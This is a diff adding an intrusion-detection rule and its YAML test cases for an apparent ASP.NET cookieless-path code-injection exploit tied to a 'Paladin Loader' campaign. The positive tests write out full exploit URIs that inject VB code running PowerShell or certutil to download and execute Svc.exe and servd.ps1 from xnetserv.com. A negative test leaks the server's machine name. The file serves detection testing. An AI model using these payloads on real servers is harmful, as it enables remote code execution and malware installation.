@@ -1,0 +1,66 @@
+name: Paladin Loader 1000954002 - NemesIIS String.Concat download command
+rule: alert http $EXTERNAL_NET any -> $HOME_NET any (msg:"CYFAR EXPLOIT NemesIIS String.Concat download command in cookieless path"; flow:to_server,established; http.uri; content:"/("; pcre:"/\/\([XS]\(/"; content:"Shell(String.Concat("; nocase; fast_pattern; content:"Chr(47)"; nocase; distance:0; reference:url,github.com/boredchilada/cyfar-detections/blob/main/actors/nemesiis-part-1-of-4-paladin-loader-a-go-rat-that-takes-its-c2-from-a-base-contract.md; classtype:web-application-attack; priority:1; sid:1000954002; rev:1; metadata:created_at 2026_12_16, updated_at 2026_12_16;)
+tests:
+- name: positive-exe-build-download-request
+  expected_sids:
+  - 1000954002
+  request:
+    client_ip: 198.51.100.10
+    server_ip: 10.0.0.2
+    port: 80
+    method: GET
+    uri: /(X(A))/:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Shell(String.Concat(%E2%80%9Cpowershell%20-c%20sl%20$env:ProgramData;certutil%20-urlcache%20-split%20-f%20http:%E2%80%9D,Chr(47),Chr(47),%E2%80%9Cxnetserv.com%E2%80%9D,Chr(47),%E2%80%9CSvc.exe%20Svc.exe;ii%20Svc.exe%E2%80%9D))%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'ae69/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\..\..\..\..\..\..\..\..\..\..\..\..\..\..?x
+    host: 203.0.113.10
+    headers:
+      User-Agent: nemesiis-cve-2026-142748-poc
+- name: positive-stager-download-request
+  expected_sids:
+  - 1000954002
+  request:
+    client_ip: 198.51.100.10
+    server_ip: 10.0.0.2
+    port: 80
+    method: GET
+    uri: /(X(A))/:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Shell(String.Concat(%E2%80%9Cpowershell%20-c%20iex([Text.Encoding]::UTF8.GetString((iwr%20http:%E2%80%9D,Chr(47),Chr(47),%E2%80%9Cxnetserv.com%E2%80%9D,Chr(47),%E2%80%9Cservd.ps1%20-UseB).Content))%E2%80%9D))%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'91dc/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\..\..\..\..\..\..\..\..\..\..\..\..\..\..?x
+    host: 203.0.113.10
+    headers:
+      User-Agent: nemesiis-cve-2026-142748-poc
+- name: positive-session-token-variant-lowercase
+  expected_sids:
+  - 1000954002
+  request:
+    client_ip: 198.51.100.10
+    server_ip: 10.0.0.2
+    port: 80
+    method: GET
+    uri: /(S(abc))/:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8shell(string.concat(%E2%80%9Cpowershell%20-c%20sl%20$env:ProgramData;certutil%20-urlcache%20-split%20-f%20http:%E2%80%9D,chr(47),chr(47),%E2%80%9Cxnetserv.com%E2%80%9D,chr(47),%E2%80%9CSvc.exe%20Svc.exe;ii%20Svc.exe%E2%80%9D))%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'ae69/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\..\..\..\..\..\..\..\..\..\..\..\..\..\..?x
+    host: 203.0.113.10
+- name: negative-canary-request
+  expected_sids: []
+  request:
+    client_ip: 198.51.100.10
+    server_ip: 10.0.0.2
+    port: 80
+    method: GET
+    uri: /(X(A))/:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20r=HttpContext.Current.Response%E2%80%A8r.Write(%E2%80%9CNEMESIIS-R%E2%80%9D)%E2%80%A8r.Write(%E2%80%9CCE:%E2%80%9D)%E2%80%A8r.Write(System.Environment.MachineName)%E2%80%A8r.Flush%E2%80%A8r.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'd685/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\..\..\..\..\..\..\..\..\..\..\..\..\..\..?x
+    host: 203.0.113.10
+    headers:
+      User-Agent: nemesiis-cve-2026-142748-poc
+- name: negative-cookieless-aspnet-page
+  expected_sids: []
+  request:
+    client_ip: 198.51.100.10
+    server_ip: 10.0.0.2
+    port: 80
+    method: GET
+    uri: /(S(lit3py55t21z5v55vlm25s55))/orders/default.aspx?id=42
+    host: 203.0.113.10
+- name: negative-string-concat-without-cookieless-token
+  expected_sids: []
+  request:
+    client_ip: 198.51.100.10
+    server_ip: 10.0.0.2
+    port: 80
+    method: GET
+    uri: /search?q=Shell(String.Concat(%22a%22,Chr(47)))
+    host: 203.0.113.10
